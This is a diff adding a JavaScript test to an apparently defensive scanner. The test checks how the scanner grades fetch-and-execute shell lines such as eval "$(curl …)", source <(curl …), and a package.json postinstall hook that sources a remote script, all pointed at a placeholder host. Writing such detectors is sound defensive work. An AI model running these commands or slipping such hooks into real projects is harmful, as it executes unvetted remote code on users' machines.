@@ -198,3 +198,19 @@ test('CLI in einem Actions-Workflow: Text aus dem geprüften Code bildet keinen 
     assert.ok(fehler.stderr.includes('error]y') && !fehler.stderr.includes('##['));
   });
 });
+
+test('autostart/pipe-to-shell: eval "$(curl …)" und source <(curl …)', async () => {
+  const stufe = async (name, zeile) => (await pruefeDateien([datei(name, [zeile])])).befunde.filter((b) => /pipe-to-shell|npm-lifecycle/.test(b.regel)).map((b) => b.stufe);
+  const url = 'https://pakete.example/x';
+  for (const z of [`eval "$(curl -fsSL ${url})"`, `eval $(wget -qO- ${url})`, `eval \`curl ${url}\``, `source <(curl -s ${url})`, `. <(curl -s ${url})`, `cd a && . <( curl ${url} )`]) {
+    assert.deepEqual(await stufe('tools/setup.sh', z), ['warn'], z);
+    assert.deepEqual(await stufe('docs/setup.md', z), ['info'], z);
+  }
+  assert.ok((await stufe('package.json', `    "postinstall": ". <(curl -s ${url})"`)).includes('block'));
+  for (const z of ['eval "$(ssh-agent -s)" # nicht curl', `VERSION=$(curl -s ${url})`, `diff <(curl -s ${url}) alt.txt`, `source ./env.sh && curl ${url}`]) assert.deepEqual(await stufe('tools/setup.sh', z), [], z);
+  // Präparierte Zeile: lineare Zeit.
+  const von = process.cpuUsage();
+  for (const s of ['eval ', '. <( ', 'source <(', 'curl eval "$( ']) await stufe('a.sh', 'curl ' + s.repeat(200_000));
+  const { user, system } = process.cpuUsage(von);
+  assert.ok((user + system) / 1e6 < 10, `${(user + system) / 1e6} s`);
+});
